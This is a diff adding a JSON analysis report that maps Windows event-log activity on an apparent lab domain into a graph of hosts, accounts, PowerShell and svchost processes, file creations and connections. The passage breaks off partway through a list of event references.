@@ -1,0 +1,3060 @@
+{
+  "id": "31e26fb5-8155-45f4-b621-6a7aea39a6bf",
+  "case_id": "3263598b-3f79-4617-b055-7e73517c71d5",
+  "mode": "llm",
+  "status": "ok",
+  "model": "openai/gpt-oss-20b",
+  "prompt_version": "analysis-v2",
+  "created_at": "2026-12-06T00:47:45.463193Z",
+  "from_cache": false,
+  "report": {
+    "mode": "llm",
+    "graph": {
+      "edges": [
+        {
+          "id": "account:nt authority\\network service->{b34bc01c-3032-5f69-6b01-000000000900}:runs",
+          "kind": "runs",
+          "source": "account:nt authority\\network service",
+          "target": "{b34bc01c-3032-5f69-6b01-000000000900}"
+        },
+        {
+          "id": "account:theshire\\pgustavo->{b34bc01c-2f95-5f69-5f01-000000000900}:runs",
+          "kind": "runs",
+          "source": "account:theshire\\pgustavo",
+          "target": "{b34bc01c-2f95-5f69-5f01-000000000900}"
+        },
+        {
+          "id": "account:theshire\\pgustavo->{b34bc01c-3031-5f69-6a01-000000000900}:runs",
+          "kind": "runs",
+          "source": "account:theshire\\pgustavo",
+          "target": "{b34bc01c-3031-5f69-6a01-000000000900}"
+        },
+        {
+          "id": "host:mordordc.theshire.local->mordordc.theshire.local:0x0:?:hosts",
+          "kind": "hosts",
+          "source": "host:mordordc.theshire.local",
+          "target": "mordordc.theshire.local:0x0:?"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226a-5f69-0c00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226a-5f69-0c00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-0e00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-0e00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-0f00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-0f00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-1000-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-1000-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-1100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-1100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-1400-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-1400-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226b-5f69-1600-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226b-5f69-1600-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-1a00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-1a00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-1b00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-1b00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-1c00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-1c00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-1e00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-1e00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-1f00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-1f00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-2100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-2100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-2200-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-2200-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-2700-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-2700-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-2b00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-2b00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226c-5f69-2d00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226c-5f69-2d00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226f-5f69-2e00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226f-5f69-2e00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226f-5f69-2f00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226f-5f69-2f00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226f-5f69-3300-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226f-5f69-3300-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-226f-5f69-3400-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-226f-5f69-3400-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3900-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3900-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3a00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3a00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3b00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3b00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3c00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3c00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3d00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3d00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-3e00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-3e00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2270-5f69-4000-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2270-5f69-4000-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2271-5f69-4800-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2271-5f69-4800-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2271-5f69-4a00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2271-5f69-4a00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2271-5f69-5100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2271-5f69-5100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2271-5f69-5500-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2271-5f69-5500-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2272-5f69-5700-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2272-5f69-5700-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2285-5f69-8000-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2285-5f69-8000-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-229c-5f69-9100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-229c-5f69-9100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22a3-5f69-9600-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22a3-5f69-9600-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22a4-5f69-9900-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22a4-5f69-9900-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22a4-5f69-9a00-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22a4-5f69-9a00-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22aa-5f69-a100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22aa-5f69-a100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22ac-5f69-b100-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22ac-5f69-b100-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22ad-5f69-b200-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22ad-5f69-b200-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-22f6-5f69-f600-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-22f6-5f69-f600-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-230d-5f69-f800-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-230d-5f69-f800-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2f8f-5f69-5e01-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2f8f-5f69-5e01-000000000900}"
+        },
+        {
+          "id": "host:workstation5.theshire.local->{b34bc01c-2f95-5f69-5f01-000000000900}:hosts",
+          "kind": "hosts",
+          "source": "host:workstation5.theshire.local",
+          "target": "{b34bc01c-2f95-5f69-5f01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1000-000000000900}->{b34bc01c-2271-5f69-5500-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226b-5f69-1000-000000000900}",
+          "target": "{b34bc01c-2271-5f69-5500-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1000-000000000900}->{b34bc01c-3032-5f69-6b01-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226b-5f69-1000-000000000900}",
+          "target": "{b34bc01c-3032-5f69-6b01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1000-000000000900}->{b34bc01c-3032-5f69-6b01-000000000900}:spawn",
+          "kind": "spawn",
+          "source": "{b34bc01c-226b-5f69-1000-000000000900}",
+          "target": "{b34bc01c-3032-5f69-6b01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->file:c:\\windows\\prefetch\\whoami.exe-b8288e39.pf:file_create",
+          "kind": "file_create",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "file:c:\\windows\\prefetch\\whoami.exe-b8288e39.pf"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->file:c:\\windows\\prefetch\\wmiprvse.exe-1628051c.pf:file_create",
+          "kind": "file_create",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "file:c:\\windows\\prefetch\\wmiprvse.exe-1628051c.pf"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226a-5f69-0c00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226a-5f69-0c00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226b-5f69-0e00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226b-5f69-0e00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226b-5f69-0f00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226b-5f69-0f00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226b-5f69-1100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226b-5f69-1100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226b-5f69-1400-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226b-5f69-1400-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226b-5f69-1600-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226b-5f69-1600-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-1a00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-1a00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-1b00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-1b00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-1c00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-1c00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-1e00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-1e00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-1f00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-1f00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-2100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-2100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-2200-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-2200-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-2700-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-2700-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-2b00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-2b00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226c-5f69-2d00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226c-5f69-2d00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226f-5f69-2f00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226f-5f69-2f00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226f-5f69-3300-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226f-5f69-3300-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-226f-5f69-3400-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-226f-5f69-3400-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3900-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3900-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3a00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3a00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3b00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3b00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3c00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3c00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3d00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3d00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-3e00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-3e00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2270-5f69-4000-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2270-5f69-4000-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2271-5f69-4800-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2271-5f69-4800-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2271-5f69-4a00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2271-5f69-4a00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2271-5f69-5100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2271-5f69-5100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2271-5f69-5500-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2271-5f69-5500-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2272-5f69-5700-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2272-5f69-5700-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-2285-5f69-8000-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-2285-5f69-8000-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-229c-5f69-9100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-229c-5f69-9100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22a4-5f69-9900-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22a4-5f69-9900-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22a4-5f69-9a00-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22a4-5f69-9a00-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22aa-5f69-a100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22aa-5f69-a100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22ac-5f69-b100-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22ac-5f69-b100-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22ad-5f69-b200-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22ad-5f69-b200-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-22f6-5f69-f600-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-22f6-5f69-f600-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-230d-5f69-f800-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-230d-5f69-f800-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-226f-5f69-2e00-000000000900}->{b34bc01c-3032-5f69-6b01-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-226f-5f69-2e00-000000000900}",
+          "target": "{b34bc01c-3032-5f69-6b01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-22a3-5f69-9600-000000000900}->{b34bc01c-3031-5f69-6a01-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-22a3-5f69-9600-000000000900}",
+          "target": "{b34bc01c-3031-5f69-6a01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-2f8f-5f69-5e01-000000000900}->{b34bc01c-3031-5f69-6a01-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-2f8f-5f69-5e01-000000000900}",
+          "target": "{b34bc01c-3031-5f69-6a01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}->domain:mordordc.theshire.local:dns",
+          "kind": "dns",
+          "source": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "target": "domain:mordordc.theshire.local"
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}->domain:workstation5:dns",
+          "kind": "dns",
+          "source": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "target": "domain:workstation5"
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}->ip:172.18.38.5:connect",
+          "kind": "connect",
+          "source": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "target": "ip:172.18.38.5"
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}->{b34bc01c-3031-5f69-6a01-000000000900}:access",
+          "kind": "access",
+          "source": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "target": "{b34bc01c-3031-5f69-6a01-000000000900}"
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}->{b34bc01c-3031-5f69-6a01-000000000900}:spawn",
+          "kind": "spawn",
+          "source": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "target": "{b34bc01c-3031-5f69-6a01-000000000900}"
+        }
+      ],
+      "nodes": [
+        {
+          "id": "host:workstation5.theshire.local",
+          "type": "host",
+          "label": "WORKSTATION5.theshire.local",
+          "badges": [],
+          "event_refs": ["E5220"]
+        },
+        {
+          "id": "{b34bc01c-2f95-5f69-5f01-000000000900}",
+          "type": "process",
+          "label": "powershell.exe",
+          "badges": [],
+          "event_refs": [
+            "E005",
+            "E030",
+            "E044",
+            "E218",
+            "E289",
+            "E290",
+            "E291",
+            "E292",
+            "E299",
+            "E300",
+            "E301",
+            "E302",
+            "E303",
+            "E363",
+            "E364",
+            "E365",
+            "E375",
+            "E381",
+            "E382",
+            "E2320",
+            "E4171",
+            "E4172",
+            "E4173",
+            "E4174",
+            "E4175",
+            "E4176",
+            "E4177",
+            "E4178",
+            "E4179",
+            "E4180",
+            "E4181",
+            "E4182",
+            "E4183",
+            "E4184",
+            "E4185",
+            "E4186",
+            "E4187",
+            "E4190",
+            "E4191",
+            "E4192",
+            "E4194",
+            "E4195",
+            "E4196",
+            "E4198",
+            "E4611",
+            "E4612",
+            "E4613",
+            "E6163",
+            "E7172",
+            "E7665",
+            "E8174",
+            "E8198",
+            "E8225",
+            "E8243"
+          ]
+        },
+        {
+          "id": "{b34bc01c-226b-5f69-1000-000000000900}",
+          "type": "process",
+          "label": "svchost.exe",
+          "badges": [],
+          "event_refs": [
+            "E006",
+            "E007",
+            "E008",
+            "E009",
+            "E045",
+            "E046",
+            "E047",
+            "E048",
+            "E293",
+            "E294",
+            "E295",
+            "E296",
+            "E297",
+            "E298",
+            "E376",
+            "E377",
+            "E378",
+            "E379",
+            "E396",
+            "E430",
+            "E932",
+            "E933",
+            "E934",
+            "E935",
+            "E936",
+            "E937",
+            "E968",
+            "E969",
+            "E2321",
+            "E2322",
+            "E2323",
+            "E2324",
+            "E2325",
+            "E2326",
+            "E2327",
+            "E2328",
+            "E2329",
+            "E2330",
+            "E4614",
+            "E4615",
+            "E4616",
+            "E4617",
+            "E4618",
+            "E4619",
+            "E4620",
+            "E4621",
+            "E4622",
+            "E4623",
+            "E4624",
+            "E4625",
+            "E4626",
+            "E4627",
+            "E4628",
+            "E4629",
+            "E4630",
+            "E4631",
+            "E4632",
+            "E4633",
+            "E4634",
+            "E4635",
+            "E4636",
+            "E4637",
+            "E4638",
+            "E4639",
+            "E4640",
+            "E4641",
+            "E4642",
+            "E4643",
+            "E4644",
+            "E4686",
+            "E4687",
+            "E4688",
+            "E4689",
+            "E6164",
+            "E6165",
+            "E6166",
+            "E6167",
+            "E6169",
+            "E6170",
+            "E6171",
+            "E6172",
+            "E7173",
+            "E7174",
+            "E7175",
+            "E7176",
+            "E7666",
+            "E7667",
+            "E7668",
+            "E7669",
+            "E7670",
+            "E7671",
+            "E7672",
+            "E7673",
+            "E8175",
+            "E8176",
+            "E8177",
+            "E8178",
+            "E8179",
+            "E8180",
+            "E8181",
+            "E8182",
+            "E8199",
+            "E8200",
+            "E8201",
